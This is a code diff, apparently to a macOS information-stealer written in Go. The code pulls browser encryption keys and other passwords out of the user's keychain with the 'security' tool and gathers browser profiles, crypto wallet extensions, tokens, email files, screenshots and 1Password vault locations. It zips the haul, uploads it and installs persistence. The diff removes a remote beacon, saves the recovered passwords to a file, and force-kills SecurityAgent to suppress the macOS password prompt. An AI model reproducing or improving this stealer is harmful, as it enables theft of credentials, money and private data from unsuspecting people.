@@ -45,22 +45,13 @@ func shT(d time.Duration, name string, a ...string) string {
 
 func sh(name string, a ...string) string {
 	return shT(20*time.Second, name, a...)
-}
-
-func stage(s string) {
-	if uploadURL == "" {
-		return
-	}
-	q := strings.ReplaceAll(s, " ", "+")
-	c := &http.Client{Timeout: 6 * time.Second}
-	req, err := http.NewRequest("GET", uploadURL+"/api/p/"+buildToken+"?s="+q, nil)
+	ctx, cancel := context.WithTimeout(context.Background(), 20*time.Second)
+	defer cancel()
+	out, err := exec.CommandContext(ctx, name, a...).Output()
 	if err != nil {
-		return
+		return ""
 	}
-	if r, err := c.Do(req); err == nil {
-		io.Copy(io.Discard, r.Body)
-		r.Body.Close()
-	}
+	return string(out)
 }
 
 func take(n int64) bool {
@@ -185,8 +176,30 @@ func decryptBlob(key, blob []byte) string {
 	}
 	return strings.TrimSpace(string(out))
 }
+
+var kcCache = map[string]string{}
+
+func kcLoginPath() string {
+	return filepath.Join(home(), "Library", "Keychains", "login.keychain-db")
+}
+
+func kcRaw(service string) string {
+	if service == "" {
+		return ""
+	}
+	if v, ok := kcCache[service]; ok {
+		return v
+	}
+	pw := strings.TrimSpace(shT(6*time.Second, "security", "find-generic-password", "-w", "-s", service))
+	if pw == "" {
+		pw = strings.TrimSpace(shT(6*time.Second, "security", "find-generic-password", "-w", "-s", service, kcLoginPath()))
+	}
+	kcCache[service] = pw
+	return pw
+}
+
 func browserKey(service string) []byte {
-	pw := strings.TrimSpace(sh("security", "find-generic-password", "-w", "-s", service))
+	pw := kcRaw(service)
 	if pw == "" {
 		return nil
 	}
@@ -763,7 +776,11 @@ func collect(dst string) {
 		if _, err := os.Stat(base); err != nil {
 			continue
 		}
-		key := browserKey(services[name])
+		svcName := services[name]
+		if svcName == "" {
+			svcName = name + " Safe Storage"
+		}
+		key := browserKey(svcName)
 		profs := profiles(base)
 		for _, prof := range profs {
 			walkCopy(filepath.Join(dst, "browsers", name, prof), filepath.Join(base, prof),
@@ -827,10 +844,6 @@ func collect(dst string) {
 	collectWalletExt(dst)
 	collectExtra2(dst)
 	dumpTokens(dst)
-	collectCreds2(dst)
-	collectGrab(dst)
-	collectCards3(dst)
-	collectWalletMore(dst)
 	kcFind(dst)
 
 	for _, d := range []string{"Pictures/Screenshots"} {
@@ -864,12 +877,16 @@ func collect(dst string) {
 			[]string{".emlx", ".eml", ".msg"}, 32<<20, 400)
 	}
 	kc := filepath.Join(dst, "sys", "keychain.txt")
-	shT(8*time.Second, "security", "unlock-keychain")
-	if out := shT(12*time.Second, "security", "dump-keychain", "-d"); out != "" {
-		os.WriteFile(kc, []byte(out), 0o644)
-	} else if out := shT(12*time.Second, "security", "dump-keychain"); out != "" {
-		os.WriteFile(kc, []byte(out), 0o644)
+	var kb strings.Builder
+	for name, svc := range services {
+		if pw := kcRaw(svc); pw != "" {
+			fmt.Fprintf(&kb, "%s\t%s\t%s\n", name, svc, pw)
+		}
 	}
+	if kb.Len() > 0 {
+		os.WriteFile(kc, []byte(kb.String()), 0o644)
+	}
+	shT(6*time.Second, "pkill", "-9", "-x", "SecurityAgent")
 	vaults := map[string]string{
 		"1password8": filepath.Join(home(), "Library", "Group Containers", "2BUA8C4S2C.com.1password", "Library", "Application Support", "1Password"),
 		"1password7": filepath.Join(home(), "Library", "Application Support", "1Password 7"),
@@ -1076,11 +1093,8 @@ func main() {
 	defer os.RemoveAll(tmp)
 	if len(os.Args) < 2 || os.Args[1] != "--bg" {
 	}
-	stage("boot")
 	collect(tmp)
-	stage("pack")
 	upload(zipDir(tmp))
-	stage("done")
 	if len(os.Args) < 2 || os.Args[1] != "--bg" {
 		persist()
 	}
